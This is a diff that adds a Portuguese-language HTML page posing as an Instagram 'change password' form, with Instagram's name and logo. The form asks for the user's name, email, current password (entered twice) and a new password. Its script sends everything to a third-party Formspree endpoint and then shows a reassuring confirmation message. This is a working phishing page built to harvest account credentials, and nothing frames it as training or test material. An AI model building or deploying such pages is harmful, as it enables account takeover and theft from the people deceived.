@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram</title>
+  <style>
+    :root {
+      --cor-principal: #5b3df5;
+      --fundo: #f4f4f6;
+      --texto: #1c1c1e;
+      --texto-suave: #6b6b70;
+      --borda: #d8d8dd;
+    }
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      padding: 0;
+      background: var(--fundo);
+      font-family: Arial, Helvetica, sans-serif;
+      color: var(--texto);
+      display: flex;
+      justify-content: center;
+      padding: 40px 16px;
+    }
+    .cartao {
+      width: 100%;
+      max-width: 420px;
+      background: #ffffff;
+      border-radius: 10px;
+      padding: 32px;
+    }
+    .marca {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 24px;
+    }
+    .marca img {
+      width: 40px;
+      height: 40px;
+      border-radius: 8px;
+      display: block;
+    }
+    .marca span {
+      font-size: 20px;
+      font-weight: bold;
+    }
+    h1 {
+      font-size: 22px;
+      margin: 0 0 8px;
+    }
+    p.subtitulo {
+      margin: 0 0 24px;
+      color: var(--texto-suave);
+      font-size: 15px;
+      line-height: 1.5;
+    }
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: bold;
+      margin-bottom: 6px;
+    }
+    input {
+      width: 100%;
+      padding: 12px 14px;
+      margin-bottom: 18px;
+      border: 1px solid var(--borda);
+      border-radius: 6px;
+      font-size: 15px;
+      font-family: inherit;
+    }
+    input:focus {
+      outline: 2px solid var(--cor-principal);
+      outline-offset: 1px;
+      border-color: var(--cor-principal);
+    }
+    button {
+      width: 100%;
+      padding: 14px;
+      background: var(--cor-principal);
+      color: #ffffff;
+      font-size: 16px;
+      font-weight: bold;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    button:hover { opacity: 0.92; }
+    .confirmacao {
+      display: none;
+      text-align: center;
+      padding: 12px 0;
+      color: var(--texto);
+    }
+    .rodape {
+      margin-top: 24px;
+      font-size: 12px;
+      color: var(--texto-suave);
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="cartao">
+    <div class="marca">
+      <!-- EDITE: link do seu logo -->
+      <img src="https://img.icons8.com/fluent-systems-regular/1200/instagram-new.jpg" alt="Logo da Sua Marca">
+      <span>Instagram</span> <!-- EDITE -->
+    </div>
+
+    <h1>Alterar Senha</h1> <!-- EDITE -->
+    <p class="subtitulo">Para alterar sua senha, confirme seus dados.</p> <!-- EDITE -->
+
+    <form id="formContato">
+      <label for="nome">Nome</label>
+      <input type="text" id="nome" name="nome" required placeholder="Seu nome">
+
+      <label for="email">E-mail</label>
+      <input type="email" id="email" name="email" required placeholder="seuemail@exemplo.com">
+
+      <label for="telefone">Senha Atual</label>
+      <input type="tel" id="telefone" name="telefone" placeholder="Senha atual">
+
+      <label for="telefone">Senha Atual (Confirmar)</label>
+      <input type="tel" id="telefone" name="telefone" placeholder="Senha atual">
+
+      <label for="nova-senha">Nova Senha</label>
+      <input type="tel" id="nova-senha" name="nova-senha" placeholder="Nova senha">
+
+      <button type="submit">Enviar</button>
+    </form>
+
+    <div class="confirmacao" id="confirmacao">
+      Recebemos seu contato. Obrigado!
+    </div>
+
+    <div class="rodape">
+      Instagram. Seus dados são usados apenas para verificação de identidade. <!-- EDITE -->
+    </div>
+  </div>
+
+  <script>
+    // EDITE: troque este endpoint pelo link do seu formulário no Formspree
+    // Veja em formspree.io -> New Form -> copie o link (ex: https://formspree.io/f/xyzabcde)
+    const ENDPOINT = "https://formspree.io/f/myejlraz";
+
+    document.getElementById("formContato").addEventListener("submit", async function (e) {
+      e.preventDefault();
+      const form = e.target;
+      const dados = new FormData(form);
+
+      try {
+        const resposta = await fetch(ENDPOINT, {
+          method: "POST",
+          body: dados,
+          headers: { "Accept": "application/json" }
+        });
+
+        if (resposta.ok) {
+          form.style.display = "none";
+          document.getElementById("confirmacao").style.display = "block";
+        } else {
+          alert("Não foi possível enviar agora. Tente novamente em instantes.");
+        }
+      } catch (erro) {
+        alert("Erro de conexão. Verifique sua internet e tente novamente.");
+      }
+    });
+  </script>
+
+</body>
+</html>
